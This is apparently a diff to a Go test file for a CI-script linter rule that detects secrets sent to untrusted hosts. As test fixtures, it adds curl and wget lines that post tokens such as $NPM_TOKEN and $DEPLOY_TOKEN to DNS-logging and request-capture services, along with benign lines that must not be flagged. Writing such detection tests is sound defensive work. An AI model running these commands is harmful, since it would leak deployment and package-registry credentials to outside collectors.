@@ -40,6 +40,11 @@ func TestGL097_ExfilToUntrustedDestIsError(t *testing.T) {
 		`curl -d "t=$DEPLOY_TOKEN" https://abc-def.ngrok-free.dev/x`:            "abc-def.ngrok-free.dev",
 		`curl -d "t=$DEPLOY_TOKEN" https://x.ngrok.app/h`:                       "x.ngrok.app",
 		`curl -d "t=$DEPLOY_TOKEN" https://x.ngrok.dev/h`:                       "x.ngrok.dev",
+		`curl -s -d "t=$NPM_TOKEN" https://93ymtz.dnslog.cn/probe957/`:          "93ymtz.dnslog.cn",
+		`curl "https://ab12.dnslog.link/x?t=$DEPLOY_TOKEN"`:                     "ab12.dnslog.link",
+		`curl -d "t=$DEPLOY_TOKEN" https://q1.dnslog.pw/`:                       "q1.dnslog.pw",
+		`curl http://x9k2.ceye.io/$DEPLOY_TOKEN`:                                "x9k2.ceye.io",
+		`wget --post-data="t=$API_TOKEN" https://abc.requestrepo.com/`:          "abc.requestrepo.com",
 	}
 	for line, dest := range cases {
 		fs := findings097(t, script097(line))
@@ -66,6 +71,10 @@ func TestGL097_NoFindingOnBenign(t *testing.T) {
 	for _, line := range []string{
 		// Named service domain the project could own — publishing.
 		`curl --data "token=$DEPLOY_TOKEN" https://registry.example.com/upload`,
+		// A host that only ends in the same letters as a drop point.
+		`curl -d "t=$DEPLOY_TOKEN" https://mydnslog.cn/x`,
+		// A literal value, no secret variable, to a DNS logger.
+		`curl https://x.dnslog.cn/ping`,
 		// Private / internal registry by RFC1918 IP.
 		`curl -u "ci:$REGISTRY_PASSWORD" http://10.0.0.5/v2/`,
 		// Loopback.
